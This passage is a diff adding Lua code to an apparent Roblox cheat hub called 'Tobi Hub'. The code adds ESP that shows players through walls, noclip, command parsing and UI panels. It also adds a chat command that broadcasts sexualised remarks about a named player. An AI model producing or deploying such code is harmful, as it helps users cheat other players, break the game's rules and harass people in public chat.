+	sf2.CanvasPosition = Vector2.new(0,sf2.CanvasPosition.Y+tl2.TextBounds.Y)
+	local size22 = sf2.CanvasSize.Y.Offset
+	tl2.TextTransparency = 0
+	local menter = tl2.MouseEnter:Connect(function()
+		game:GetService("RunService").RenderStepped:Wait()
+		Hovercmdi.Visible = true
+		local pass = func.."\n"..usage
+		updatehovertext(pass)
+	end)
+	local mleave = tl2.MouseLeave:Connect(function()
+		Hovercmdi.Visible = false
+	end)
+end
+
+Cmdsearch.FocusLost:Connect(function()
+	Scrollingcmdi:ClearAllChildren()
+	if Cmdsearch.Text ~= "" then
+		local cmdloop1 = 0
+		local cmdloop2 = 0
+		for i,v in pairs(CMDS.commands) do
+			local aliases = ""
+			cmdloop2 = cmdloop2 + 1
+			for o,b in pairs(CMDS.aliases) do
+				if i == b then
+					cmdloop1 = cmdloop1 + 1
+					aliases = aliases..o..", "
+					if cmdloop1%200 == 0 then
+						game:GetService("RunService").RenderStepped:Wait()
+					end
+				end
+			end
+			aliases = aliases:sub(1,#aliases-2)
+			local usage = "()"
+			if CMDS.usage[i] then
+				usage = CMDS.usage[i]
+			end
+			if aliases:find(Cmdsearch.Text) or i:find(Cmdsearch.Text) then
+				CreateCMDLabel(cmdloop2,i,aliases,v,usage)
+			end
+		end
+	else
+		local cmdloop1 = 0
+		local cmdloop2 = 0
+		for i,v in pairs(CMDS.commands) do
+			local aliases = ""
+			cmdloop2 = cmdloop2 + 1
+			for o,b in pairs(CMDS.aliases) do
+				if i == b then
+					cmdloop1 = cmdloop1 + 1
+					aliases = aliases..o..", "
+					if cmdloop1%200 == 0 then
+						game:GetService("RunService").RenderStepped:Wait()
+					end
+				end
+			end
+			aliases = aliases:sub(1,#aliases-2)
+			local usage = ""
+			if CMDS.usage[i] then
+				usage = CMDS.usage[i]
+			end
+			CreateCMDLabel(cmdloop2,i,aliases,v,usage)
+		end
+	end
+end)
+
+function refresh()
+	local oldpos = cmdlp.Character.HumanoidRootPart.CFrame
+	cmdlp.Character.Humanoid.Health = 0
+	if cmdlp.Character:FindFirstChild("Head") then cmdlp.Character.Head:Destroy() end
+	cmdlp.CharacterAdded:Wait()
+	cmdlp.Character:WaitForChild("HumanoidRootPart")
+	cmdlp.Character.HumanoidRootPart.CFrame = oldpos
+end
+
+function IESP(v)
+	spawn(function()
+		for i,n in pairs(cmdlp.PlayerGui:GetChildren()) do
+			if n.Name == v:GetFullName()..'_IESP' then
+				n:Destroy()
+			end
+		end
+		wait()
+		IESPholder = Instance.new("Folder", cmdlp.PlayerGui)
+		IESPholder.Name = v:GetFullName()..'_IESP'
+		local a = Instance.new("BoxHandleAdornment", IESPholder)
+		a.Name = v.Name
+		a.Adornee = v
+		a.AlwaysOnTop = true
+		a.ZIndex = 0
+		a.Size = v.Size
+		a.Transparency = 0.8
+		a.Color = v.BrickColor
+		local BillboardGui = Instance.new("BillboardGui", IESPholder)
+		local TextLabel = Instance.new("TextLabel", getParent)
+		BillboardGui.Adornee = v
+		BillboardGui.Name = v.Name
+		BillboardGui.Size = UDim2.new(0, 100, 0, 150)
+		BillboardGui.StudsOffset = Vector3.new(0, 1, 0)
+		BillboardGui.AlwaysOnTop = true
+		TextLabel.Parent = BillboardGui
+		TextLabel.BackgroundTransparency = 1
+		TextLabel.Position = UDim2.new(0, 0, 0, -60)
+		TextLabel.Size = UDim2.new(0, 100, 0, 100)
+		TextLabel.Font = Enum.Font.SourceSansSemibold
+		TextLabel.TextSize = 20
+		TextLabel.TextColor3 = Color3.new(1, 1, 1)
+		TextLabel.TextStrokeTransparency = 0.6
+		TextLabel.TextYAlignment = Enum.TextYAlignment.Bottom
+		TextLabel.Text = v.Name
+	end)
+end
+
+workspace.DescendantAdded:Connect(function(i)
+	if IESPenabled then
+		local pi = i.Name:lower()
+		local pt = "handle"
+		local pt1 = "tool"
+		local pt2 = "item"
+		local z = string.find(pi,pt)
+		local z1 = string.find(pi,pt1)
+		local z2 = string.find(pi,pt2)
+		if i:IsA("BasePart") and i.Parent.ClassName ~= "Accessory" then
+			if z ~= nil or z1 ~= nil or z2 ~= nil then
+				IESP(i)
+			end
+		end
+	end
+end)
+
+workspace.DescendantRemoving:connect(function(i)
+	if IESPenabled then
+		for a,v in pairs(cmdlp.PlayerGui:GetChildren()) do
+			if v.Name == i:GetFullName()..'_IESP' then
+				v:Destroy()
+			end
+		end
+	end
+end)
+
+function ESP(plr)
+	spawn(function()
+		for _,v in pairs(cmdlp.PlayerGui:GetChildren()) do
+			if v.Name == plr.Name..'_ESP' then
+				v:Destroy()
+			end
+		end
+		wait()
+		if plr.Character and plr.Name ~= cmdp.LocalPlayer.Name and not cmdp.LocalPlayer.PlayerGui:FindFirstChild(plr.Name..'_ESP') then
+			local ESPholder = Instance.new("Folder", cmdlp.PlayerGui)
+			ESPholder.Name = plr.Name..'_ESP'
+			for b,n in pairs(plr.Character:GetChildren()) do
+				if (n:IsA("BasePart")) then
+					local a = Instance.new("BoxHandleAdornment", ESPholder)
+					a.Name = plr.Name
+					a.Adornee = n
+					a.AlwaysOnTop = true
+					a.ZIndex = 0
+					a.Size = n.Size
+					a.Transparency = 0.8
+					for i,m in pairs(plr.Character:GetChildren()) do
+						if m:IsA("Part") or m:IsA("MeshPart") then
+							if m.Name ~= "HumanoidRootPart" and m.Name ~= "Handle" or (m:IsA("Part")) then
+								m.Material = "ForceField"
+								a.Color = m.BrickColor
+							end
+						end
+					end
+				end
+			end
+			if plr.Character and plr.Character:FindFirstChild('Head') then
+				local BillboardGui = Instance.new("BillboardGui", ESPholder)
+				local TextLabel = Instance.new("TextLabel", getParent)
+				BillboardGui.Adornee = plr.Character.Head
+				BillboardGui.Name = plr.Name
+				BillboardGui.Size = UDim2.new(0, 100, 0, 150)
+				BillboardGui.StudsOffset = Vector3.new(0, 1, 0)
+				BillboardGui.AlwaysOnTop = true
+				TextLabel.Parent = BillboardGui
+				TextLabel.BackgroundTransparency = 1
+				TextLabel.Position = UDim2.new(0, 0, 0, -60)
+				TextLabel.Size = UDim2.new(0, 100, 0, 100)
+				TextLabel.Font = Enum.Font.SourceSansSemibold
+				TextLabel.TextSize = 20
+				TextLabel.TextColor3 = Color3.new(1, 1, 1)
+				TextLabel.TextStrokeTransparency = 0.6
+				TextLabel.TextYAlignment = Enum.TextYAlignment.Bottom
+				plr.CharacterAdded:Connect(function()
+					if ESPenabled then
+						espLoopFunc:Disconnect()
+						ESPholder:Destroy()
+					repeat wait(1) until plr.Character:FindFirstChild('HumanoidRootPart') and plr.Character:FindFirstChild('Humanoid')
+						ESP(plr)
+					end
+				end)
+				local function espLoop()
+					if cmdlp.PlayerGui:FindFirstChild(plr.Name..'_ESP') then
+						if plr.Character:FindFirstChild('HumanoidRootPart') and plr.Character:FindFirstChild('Humanoid') then
+							TextLabel.Text = plr.Name.."|Studs: ".. math.floor((cmdlp.Character.HumanoidRootPart.Position - plr.Character.HumanoidRootPart.Position).magnitude).."|Health: "..plr.Character.Humanoid.Health
+						end
+					else
+						espLoopFunc:Disconnect()
+					end
+				end
+				espLoopFunc = game:GetService("RunService").RenderStepped:Connect(espLoop)
+			end
+		end
+	end)
+end
+
+cmdp.PlayerRemoving:connect(function(player)
+	for _,v in pairs(cmdlp.PlayerGui:GetChildren()) do
+		if v.Name == player.Name..'_ESP' or v.Name == player.Name..'_LC' then
+			v:Destroy()
+		end
+	end
+end)
+
+if Noclipping then
+	Noclipping:Disconnect()
+end
+Clip = true
+function noclip()
+	Clip = false
+	function NoclipLoop()
+		if Clip == false and cmdlp.Character ~= nil then
+			for _, child in pairs(cmdlp.Character:GetDescendants()) do
+				if child:IsA("BasePart") and child.CanCollide == true then
+					child.CanCollide = false
+				end
+			end
+		end
+	end
+	Noclipping = game:GetService('RunService').Stepped:connect(NoclipLoop)
+end
+
+pcall(function()
+	cmdlp.CharacterAdded:Connect(function()
+		wait(1)
+		if conFly then
+			if FLYING then
+				FLYING = false
+				if cmdlp.Character.Humanoid then
+					cmdlp.Character.Humanoid.PlatformStand = false 
+				end
+				sFLY()
+				speedofthefly = permflyspeed
+			end
+		end
+		if Clip == false then
+			Clip = true
+			wait()
+			Clip = false
+		end
+	end)
+end)
+---------------------------------------|
+-- Commands: --------------------------|
+if cmdrs:FindFirstChild("DefaultChatSystemChatEvents") and cmdrs.DefaultChatSystemChatEvents:FindFirstChild("SayMessageRequest") then sayremote = cmdrs.DefaultChatSystemChatEvents.SayMessageRequest end
+function opx(f,text)
+	if not ChatBind then
+		output9.Text = output8.Text
+		output8.Text = output7.Text
+		output7.Text = output6.Text
+		output6.Text = output5.Text
+		output5.Text = output4.Text
+		output4.Text = output3.Text
+		output3.Text = output2.Text
+		output2.Text = output1.Text
+		if f == "*" then
+			output1.Text = "[*] "..text
+		elseif f == "-" then
+			output1.Text = "[-] "..text
+		end
+	else
+		if f == "*" then
+			sayremote:FireServer("[Tobi Hub] [*] "..text, "All")
+		elseif f == "-" then
+			sayremote:FireServer("[Tobi Hub] [-] "..text, "All")
+		end
+	end
+end
+
+function alignFunctions(getArgs)
+	arguments = string.split(getArgs," ")
+	function getstring(begin)
+		local start = begin-1
+		local AA = ''
+		for i,v in pairs(arguments) do
+			if i > start then
+				if AA ~= '' then
+					AA = AA .. ' ' .. v
+				else
+					AA = AA .. v
+				end
+			end
+		end
+		return AA
+	end
+	arguments[1] = arguments[1]:lower()
+end
+
+function findCmd(cmd_name)
+	if CMDS.commands[cmd_name:lower()] then
+		return cmd_name:lower()
+	elseif CMDS.aliases[cmd_name:lower()] then
+		return CMDS.aliases[cmd_name:lower()]
+	else
+		return nil
+	end
+end
+
+local noCMD = false
+
+function HDAdminCheck()
+	if cmdrs:FindFirstChild("HDAdminClient") then
+		for i,v in pairs(cmdrs.HDAdminClient.Signals.RetrieveServerRanks:InvokeServer()) do
+			if v.Player == cmdlp then
+				return true
+			end
+		end
+	end
+	return false
+end
+
+HDBanString = {["itle"] = "", [""] = ""}
+CMDS.hd = {}
+
+function CheckHDList(str)
+	for i,v in pairs(CMDS.hd) do
+		if v == str then
+			return true
+		end
+	end
+	return false
+end
+
+fixedArgs = false
+Debugging = false
+local History = {}
+
+getgenv().useCommand = {}
+getgenv().arguments = {}
+
+function executeCommand(com)
+	wait(.1)
+	if com:lower():sub(1,#prefix) == prefix then
+		com = com:sub(#prefix+1,#com)
+	elseif com:lower():sub(1,1) == '.' then
+		com = com:sub(2,#com)
+	end
+	if com ~= "" then
+		local matchCommand = ""
+		alignFunctions(com)
+		local cmdsy = findCmd(arguments[1])
+		if cmdsy then
+			History[#History+1] = com
+			updatesaves()
+			if fixedArgs == false then
+				if commandsLoaded() and noCMD == false then
+					if Debugging == false then
+						useCommand[cmdsy]()
+					else
+						pcall(function() useCommand[cmdsy]() end)
+					end
+				elseif noCMD == true and cmdsy == "yescommands" then
+					useCommand[cmdsy]()
+				else
+					opx("*","Need help? Join our discord! "..cordCode)
+				end
+			else
+				opx("*","Need help? Join our discord! "..cordCode)
+			end
+		else
+			local invalidString = getstring(1)
+			if #invalidString > 38 then
+				invalidString = invalidString:sub(1,35).."..."
+			end
+			opx("*",invalidString.." is not a valid command.")
+		end
+	end    
+end
+
+cmd.FocusLost:connect(function()
+	local comsToExe = cmd.Text:split(";;")
+	cmd.Text = ""
+	for i,v in pairs(comsToExe) do
+		executeCommand(v)
+	end
+end)
+
+function useCommand.prefix()
+	opx("-","Your prefix is "..prefix.." or .")
+end
+
+function useCommand.promptnew()
+	if arguments[2] == "name" then
+		prompt = cmdlp.Name.." >"
+		updatesaves()
+		user.Text = cmdlp.Name.." >"
+		opx("-","Prompt name set to username")
+	else
+		prompt = getstring(2).." >"
+		updatesaves()
+		user.Text = getstring(2).." >"
+		opx("-","Prompt name set to "..getstring(2))
+	end
+end
+
+function useCommand.prefixnew()
+	if arguments[2] then
+		prefix = arguments[2]
+		updatesaves()
+		opx("-","Prefix set to "..arguments[2])
+	else
+		opx("*","2 arguments are required for this command!")
+	end
+end
+
+function useCommand.boobsize()
+	if arguments[2] then
+		target = findplr(arguments[2])
+		if target then
+			local BBtable = {"Baby size","Tiny","Medium size","Normal Size","Large","Gigantic","Anime size"}
+			math.randomseed(target.UserId + 20)
+			local pickBB = math.random(1,#BBtable)
+			opx("-",target.Name.." has "..BBtable[pickBB].." roboobs")
+			sayremote:FireServer(target.Name.." has "..BBtable[pickBB].." roboobs","All")
+		else
+			opx("*","Player does not exist!")
+		end
+	else
+		opx("*","2 arguments are required for this command!")
+	end
+end
+
+function useCommand.hotkeyopen()
+	if arguments[2] then
+		hotkeyopen = arguments[2]:lower()
+		updatesaves()
+		opx("-","Hotkey set to "..arguments[2])
+	else
+		opx("*","2 arguments are required for this command!")
+	end
+end
+
+
+function useCommand.hotkeyfocus()
+	if arguments[2] then
+		hotkeyfocus = arguments[2]:lower()
+		updatesaves()
+		opx("-","Hotkey set to "..arguments[2])
+	else
+		opx("*","2 arguments are required for this command!")
+	end
+end
+
+ManageHolderEnter = Instance.new("Frame", getParent)
+MangeScrollEnter = Instance.new("ScrollingFrame", getParent)
+BtnAddEnter = Instance.new("TextButton", getParent)
+BtnClearEnter = Instance.new("TextButton", getParent)
+ManageTitleEnter = Instance.new("TextLabel", getParent)
+SlideOutEnter = Instance.new("Frame", getParent)
+Edit1Enter = Instance.new("TextBox", getParent)
+Edit2Enter = Instance.new("TextBox", getParent)
+Edit3Enter = Instance.new("TextBox", getParent)
+TitleSlideEnter = Instance.new("TextLabel", getParent)
+CancelBtnEnter = Instance.new("TextButton", getParent)
+ApplyBtnEnter = Instance.new("TextButton", getParent)
+BtnExitEnter = Instance.new("TextButton", getParent)
+
+ManageHolderEnter.Name = "ManageHolderEnter"
+ManageHolderEnter.Parent = Unnamed
+ManageHolderEnter.BackgroundColor3 = Color3.fromRGB(52, 52, 52)
+ManageHolderEnter.BackgroundTransparency = -0.010
+ManageHolderEnter.BorderSizePixel = 0
+ManageHolderEnter.Position = UDim2.new(0.33610791, 0, 0.279678553, 0)
+ManageHolderEnter.Size = UDim2.new(0, 424, 0, 294)
+ManageHolderEnter.Active = true
+createDrag(ManageHolderEnter)
+ManageHolderEnter.Visible = false
+
+MangeScrollEnter.Name = "MangeScrollEnter"
+MangeScrollEnter.Parent = ManageHolderEnter
+MangeScrollEnter.BackgroundColor3 = Color3.fromRGB(58, 58, 58)
+MangeScrollEnter.BorderSizePixel = 0
+MangeScrollEnter.Position = UDim2.new(0.0268278271, 0, 0.10493198, 0)
+MangeScrollEnter.Size = UDim2.new(0, 401, 0, 214)
+
+function Template2(name,entry)
+	local TemplateFrame = Instance.new("Frame", getParent)
+	local TemplateName = Instance.new("TextLabel", getParent)
+	local TemplateBtnRemove = Instance.new("TextButton", getParent)
+	local TemplateBtnAdd = Instance.new("TextButton", getParent)
+	local alls2 = 5
+	for _,v in pairs(MangeScrollEnter:GetChildren()) do
+		if v then
+			alls2 = v.Size.Y.Offset + alls2+5
+		end
+		if not v then
+			alls2 = 5
+		end
+	end
+	TemplateFrame.Name = name
+	TemplateFrame.Parent = MangeScrollEnter
+	TemplateFrame.BackgroundColor3 = Color3.fromRGB(77, 77, 77)
+	TemplateFrame.BorderSizePixel = 0
+	TemplateFrame.Position = UDim2.new(-1,0,0,alls2)
+	TemplateFrame.Size = UDim2.new(0, 368, 0, 19)
+
+	TemplateName.Name = "TemplateName"
+	TemplateName.Parent = TemplateFrame
+	TemplateName.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	TemplateName.BackgroundTransparency = 1.000
+	TemplateName.BorderSizePixel = 0
+	TemplateName.Position = UDim2.new(0.0231884252, 0, 0, 0)
+	TemplateName.Size = UDim2.new(0, 191, 0, 19)
+	TemplateName.Font = Enum.Font.GothamBlack
+	TemplateName.Text = name.."|"..entry
+	TemplateName.TextColor3 = Color3.fromRGB(255, 255, 255)
+	TemplateName.TextSize = 14.000
+	TemplateName.TextXAlignment = Enum.TextXAlignment.Left
+
+	TemplateBtnRemove.Name = "TemplateBtnRemove"
+	TemplateBtnRemove.Parent = TemplateFrame
+	TemplateBtnRemove.BackgroundColor3 = Color3.fromRGB(176, 176, 176)
+	TemplateBtnRemove.BackgroundTransparency = 0.700
+	TemplateBtnRemove.BorderSizePixel = 0
+	TemplateBtnRemove.Position = UDim2.new(0.859420359, 0, 0, 0)
+	TemplateBtnRemove.Size = UDim2.new(0, 51, 0, 19)
+	TemplateBtnRemove.Font = Enum.Font.Gotham
+	TemplateBtnRemove.Text = "Remove"
+	TemplateBtnRemove.TextColor3 = Color3.fromRGB(255, 255, 255)
+	TemplateBtnRemove.TextSize = 12.000
+	TemplateBtnRemove.MouseButton1Down:Connect(function()
+		table.remove(enterCMD,entry)
+		TemplateBtnRemove.Parent:Destroy()
+		updatesaves()
+	end)
+
+	TemplateBtnAdd.Name = "TemplateBtnAdd"
+	TemplateBtnAdd.Parent = TemplateFrame
+	TemplateBtnAdd.BackgroundColor3 = Color3.fromRGB(176, 176, 176)
+	TemplateBtnAdd.BackgroundTransparency = 0.700
+	TemplateBtnAdd.BorderSizePixel = 0
+	TemplateBtnAdd.Position = UDim2.new(0.699094296, 0, 0, 0)
+	TemplateBtnAdd.Size = UDim2.new(0, 51, 0, 19)
+	TemplateBtnAdd.Font = Enum.Font.Gotham
+	TemplateBtnAdd.Text = "Edit"
+	TemplateBtnAdd.TextColor3 = Color3.fromRGB(255, 255, 255)
+	TemplateBtnAdd.TextSize = 12.000
+	TemplateBtnAdd.MouseButton1Down:Connect(function()
+		SlideOutEnter.Visible = true
+		SlideOutEnter:TweenSize(UDim2.new(0, 215, 0, 294), 'In', 'Quint', 0.5)
+		CurrentEdit = entry
+		TitleSlideEnter.Text = enterCMD[entry].N
+		updatesaves()
+	end)
+
+	TemplateFrame:TweenPosition(UDim2.new(0,3,0,alls2), 'In', 'Quint', 0.5)
+end
+
+BtnAddEnter.Name = "BtnAddEnter"
+BtnAddEnter.Parent = ManageHolderEnter
+BtnAddEnter.BackgroundColor3 = Color3.fromRGB(58, 58, 58)
+BtnAddEnter.BorderSizePixel = 0
+BtnAddEnter.Position = UDim2.new(0.026827829, 0, 0.864668369, 0)
+BtnAddEnter.Size = UDim2.new(0, 85, 0, 33)
+BtnAddEnter.Font = Enum.Font.Gotham
+BtnAddEnter.Text = "Add"
+BtnAddEnter.TextColor3 = Color3.fromRGB(255, 255, 255)
+BtnAddEnter.TextSize = 14.000
+BtnAddEnter.MouseButton1Down:Connect(function()
+	SlideOutEnter.Visible = true
+	SlideOutEnter:TweenSize(UDim2.new(0, 215, 0, 294), 'In', 'Quint', 0.5)
+	enterCMD[#enterCMD+1] = {N = "Unnamed"}
+	CurrentEdit = #enterCMD
+	TitleSlideEnter.Text = enterCMD[#enterCMD].N
+	Template2(enterCMD[#enterCMD].N,#enterCMD)
+	updatesaves()
+end)
+
+BtnClearEnter.Name = "BtnClearEnter"
+BtnClearEnter.Parent = ManageHolderEnter
+BtnClearEnter.BackgroundColor3 = Color3.fromRGB(58, 58, 58)
+BtnClearEnter.BorderSizePixel = 0
+BtnClearEnter.Position = UDim2.new(0.244457483, 0, 0.864668369, 0)
+BtnClearEnter.Size = UDim2.new(0, 85, 0, 33)
+BtnClearEnter.Font = Enum.Font.Gotham
+BtnClearEnter.Text = "Clear"
+BtnClearEnter.TextColor3 = Color3.fromRGB(255, 255, 255)
+BtnClearEnter.TextSize = 14.000
+BtnClearEnter.MouseButton1Down:Connect(function()
+	MangeScrollEnter:ClearAllChildren()
+	enterCMD = {}
+	Edit1Enter.Text = ""
+	Edit2Enter.Text = ""
+	Edit3Enter.Text = ""
+	SlideOutEnter.Visible = false
+	SlideOutEnter:TweenSize(UDim2.new(0, 0, 0, 294), 'Out', 'Quint', 0.5)
+	CurrentEdit = ""
+	updatesaves()
+end)
+
+ManageTitleEnter.Name = "ManageTitleEnter"
+ManageTitleEnter.Parent = ManageHolderEnter
+ManageTitleEnter.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ManageTitleEnter.BackgroundTransparency = 1.000
+ManageTitleEnter.Position = UDim2.new(0.263266504, 0, 0.00765306223, 0)
+ManageTitleEnter.Size = UDim2.new(0, 200, 0, 32)
+ManageTitleEnter.Font = Enum.Font.GothamSemibold
+ManageTitleEnter.Text = "Tobi Hub EnterCMDs MANAGER"
+ManageTitleEnter.TextColor3 = Color3.fromRGB(255, 255, 255)
+ManageTitleEnter.TextSize = 14.000
+
+SlideOutEnter.Name = "SlideOutEnter"
+SlideOutEnter.Parent = ManageHolderEnter
+SlideOutEnter.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+SlideOutEnter.BackgroundTransparency = 0.500
+SlideOutEnter.BorderSizePixel = 0
+SlideOutEnter.Position = UDim2.new(-0.507332683, 0, 0, 0)
+SlideOutEnter.Size = UDim2.new(0, 0, 0, 294)
+SlideOutEnter.Visible = false
+
+Edit1Enter.Name = "Edit1Enter"
+Edit1Enter.Parent = SlideOutEnter
+Edit1Enter.BackgroundColor3 = Color3.fromRGB(71, 71, 71)
+Edit1Enter.BorderSizePixel = 0
+Edit1Enter.Position = UDim2.new(0.0325581394, 0, 0.0850340128, 0)
+Edit1Enter.Size = UDim2.new(0, 200, 0, 26)
+Edit1Enter.Font = Enum.Font.Gotham
+Edit1Enter.PlaceholderColor3 = Color3.fromRGB(230, 230, 230)
+Edit1Enter.PlaceholderText = "Enter command here"
+Edit1Enter.Text = ""
+Edit1Enter.TextColor3 = Color3.fromRGB(255, 255, 255)
+Edit1Enter.TextSize = 14.000
+
+Edit2Enter.Name = "Edit2Enter"
+Edit2Enter.Parent = SlideOutEnter
+Edit2Enter.BackgroundColor3 = Color3.fromRGB(71, 71, 71)
+Edit2Enter.BorderSizePixel = 0
+Edit2Enter.Position = UDim2.new(0.0325581394, 0, 0.204081625, 0)
+Edit2Enter.Size = UDim2.new(0, 200, 0, 26)
+Edit2Enter.Font = Enum.Font.Gotham
+Edit2Enter.PlaceholderColor3 = Color3.fromRGB(230, 230, 230)
+Edit2Enter.PlaceholderText = "Enter ... here"
+Edit2Enter.Text = ""
+Edit2Enter.TextColor3 = Color3.fromRGB(255, 255, 255)
+Edit2Enter.TextSize = 14.000
+
+Edit3Enter.Name = "Edit3Enter"
+Edit3Enter.Parent = SlideOutEnter
+Edit3Enter.BackgroundColor3 = Color3.fromRGB(71, 71, 71)
+Edit3Enter.BorderSizePixel = 0
+Edit3Enter.Position = UDim2.new(0.0325581394, 0, 0.31292516, 0)
+Edit3Enter.Size = UDim2.new(0, 200, 0, 26)
+Edit3Enter.Font = Enum.Font.Gotham
+Edit3Enter.PlaceholderColor3 = Color3.fromRGB(230, 230, 230)
+Edit3Enter.PlaceholderText = "Enter ... here"
+Edit3Enter.Text = ""
+Edit3Enter.TextColor3 = Color3.fromRGB(255, 255, 255)
+Edit3Enter.TextSize = 14.000
+
+TitleSlideEnter.Name = "TitleSlideEnter"
+TitleSlideEnter.Parent = SlideOutEnter
+TitleSlideEnter.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+TitleSlideEnter.BackgroundTransparency = 1.000
+TitleSlideEnter.Position = UDim2.new(0.0307083577, 0, -0.0161564611, 0)
+TitleSlideEnter.Size = UDim2.new(0, 200, 0, 32)
+TitleSlideEnter.Font = Enum.Font.GothamSemibold
+TitleSlideEnter.Text = "..."
+TitleSlideEnter.TextColor3 = Color3.fromRGB(255, 255, 255)
+TitleSlideEnter.TextSize = 14.000
+
+CancelBtnEnter.Name = "CancelBtnEnter"
+CancelBtnEnter.Parent = SlideOutEnter
+CancelBtnEnter.BackgroundColor3 = Color3.fromRGB(58, 58, 58)
+CancelBtnEnter.BorderSizePixel = 0
+CancelBtnEnter.Position = UDim2.new(0.561230242, 0, 0.442899674, 0)
+CancelBtnEnter.Size = UDim2.new(0, 85, 0, 33)
+CancelBtnEnter.Font = Enum.Font.Gotham
+CancelBtnEnter.Text = "Cancel"
+CancelBtnEnter.TextColor3 = Color3.fromRGB(255, 255, 255)
+CancelBtnEnter.TextSize = 14.000
+CancelBtnEnter.MouseButton1Down:Connect(function()
+	Edit1Enter.Text = ""
+	Edit2Enter.Text = ""
+	Edit3Enter.Text = ""
+	SlideOutEnter.Visible = false
+	SlideOutEnter:TweenSize(UDim2.new(0, 0, 0, 294), 'Out', 'Quint', 0.5)
+	CurrentEdit = ""
+end)
+
+function MakeChanges(title,new)
+	for _,v in pairs(MangeScrollEnter:GetChildren()) do
+		if v.Name == title then
+			v.Name = new
+			xText = v.TemplateName.Text:split("|")
+			v.TemplateName.Text = new.."|"..xText[2]
+		end
+	end
+end
+
+ApplyBtnEnter.Name = "ApplyBtnEnter"
+ApplyBtnEnter.Parent = SlideOutEnter
+ApplyBtnEnter.BackgroundColor3 = Color3.fromRGB(58, 58, 58)
+ApplyBtnEnter.BorderSizePixel = 0
+ApplyBtnEnter.Position = UDim2.new(0.0318313837, 0, 0.442899674, 0)
+ApplyBtnEnter.Size = UDim2.new(0, 85, 0, 33)
+ApplyBtnEnter.Font = Enum.Font.Gotham
+ApplyBtnEnter.Text = "Apply"
+ApplyBtnEnter.TextColor3 = Color3.fromRGB(255, 255, 255)
+ApplyBtnEnter.TextSize = 14.000
+ApplyBtnEnter.MouseButton1Down:Connect(function()
+	enterCMD[CurrentEdit] = {N = Edit1Enter.Text}
+	MakeChanges(TitleSlideEnter.Text,Edit1Enter.Text)
+	Edit1Enter.Text = ""
+	Edit2Enter.Text = ""
+	Edit3Enter.Text = ""
+	SlideOutEnter.Visible = false
+	SlideOutEnter:TweenSize(UDim2.new(0, 0, 0, 294), 'Out', 'Quint', 0.5)
+	CurrentEdit = ""
+	updatesaves()
+end)
+
+BtnExitEnter.Name = "BtnExitEnter"
+BtnExitEnter.Parent = ManageHolderEnter
+BtnExitEnter.BackgroundColor3 = Color3.fromRGB(58, 58, 58)
+BtnExitEnter.BackgroundTransparency = 1.000
+BtnExitEnter.BorderSizePixel = 0
+BtnExitEnter.Position = UDim2.new(0.950231194, 0, -0.00778063387, 0)
+BtnExitEnter.Size = UDim2.new(0, 28, 0, 26)
+BtnExitEnter.Font = Enum.Font.GothamBold
+BtnExitEnter.Text = "X"
+BtnExitEnter.TextColor3 = Color3.fromRGB(255, 255, 255)
+BtnExitEnter.TextSize = 14.000
+BtnExitEnter.MouseButton1Down:Connect(function()
+	for i,_ in pairs(enterCMD) do
+		if _.N == "Unnamed" then
+			table.remove(enterCMD, i)
+		end
+	end
+	ManageHolderEnter.Visible = false
+	Edit1Enter.Text = ""
+	Edit2Enter.Text = ""
+	Edit3Enter.Text = ""
+	SlideOutEnter.Visible = false
+	SlideOutEnter:TweenSize(UDim2.new(0, 0, 0, 294), 'Out', 'Quint', 0.5)
+	CurrentEdit = ""
+	updatesaves()
+end)
+
+function useCommand.entercmdnew()
+	if arguments[2] then
+		enterCMD[#enterCMD+1] = {N = getstring(2)}
+		updatesaves()
+		opx("-","Added "..getstring(2).." to enter cmds")
+	else
+		opx("*","2 arguments are required for this command!")
+	end
+end
+
+function useCommand.entercmds()
+	opx("-","Opened enter cmd manager")
+	MangeScrollEnter:ClearAllChildren()
+	ManageHolderEnter.Visible = true
+	for i,_ in pairs(enterCMD) do
+		Template2(enterCMD[i].N,i)
+	end
+end
+
+function useCommand.listentercmds()
+	if #enterCMD ~= 0 then
+		xECMD = #enterCMD.." | "
+		for i = 1,#enterCMD do
+			xEMD = xECMD..enterCMD[i].N..", "
+		end
+		opx("-","Listed enter cmds")
+		opxL("Enter Commands",xECMD)
+	else
+		opx("*","You have no enter cmds!")
+	end
+end
+
+function useCommand.entercmddel()
+	if arguments[2] then
+		if #enterCMD ~= 0 then
+			for i = 1,#enterCMD do
+				if enterCMD[i].N == getstring(2) then
+					table.remove(enterCMD, i)
+					updatesaves()
+				end
+			end
+			opx("Removed "..getstring(2).." from enter cmds")
+		else
+			opx("*","You have no enter cmds!")
+		end
+	else
+		opx("*","2 arguments are required for this command!")
+	end
+end
+
+function useCommand.entercmdsclr()
+	if #enterCMD ~= 0 then
+		enterCMD = {}
+		updatesaves()
+		opx("-","Cleared all enter cmds")
+	else
+		opx("*","You have no enter cmds!")
+	end
+end
+
+function useCommand.eightballpu()
+	local eightball = {"Maybe","Possibly","No","Yes","Never","Don't get your hopes up","100%","0%","50%","Likely","Extremely Likely","Almost Certain","Impossible","Possible","Currently... no","Maybe later on in life","Aha... Good luck on that one","This will definently happen buddy","Stop asking me questions","Hmm..."}
+	local value = math.random(1,#eightball)
+	local picked_value = eightball[value]
+	sayremote:FireServer("8Ball says: "..tostring(picked_value), "All")
+	opx("8Ball says: "..tostring(picked_value))
+end
+
+function useCommand.eightballpr()
+	local eightball = {"Maybe","Possibly","No","Yes","Never","Don't get your hopes up","100%","0%","50%","Likely","Extremely Likely","Almost Certain","Impossible","Possible","Currently... no","Maybe later on in life","Aha... Good luck on that one","This will definently happen buddy","Stop asking me questions","Hmm..."}
+	local value = math.random(1,#eightball)
+	local picked_value = eightball[value]
+	opx("8Ball says: "..tostring(picked_value))
+end
+
+function useCommand.pi()
+	opx("-","Pi is "..math.pi)
+end
+
+local helpCode = cordCode
+function useCommand.support()
+	if arguments[2] == "cb" or arguments[2] == "copy" then
+		setclipboard(helpCode)
+	end
+	opx("-","The link for support is "..helpCode)
+end
+
+function useCommand.commands()
+	Scrollingcmdi:ClearAllChildren()
+	cmdsholder.Visible = true
+	local cmdloop1 = 0
+	local cmdloop2 = 0
+	for i,v in pairs(CMDS.commands) do
+		local aliases = ""
+		cmdloop2 = cmdloop2 + 1
+		for o,b in pairs(CMDS.aliases) do
+			if i == b then
+				cmdloop1 = cmdloop1 + 1
+				aliases = aliases..o..", "
+				if cmdloop1%200 == 0 then
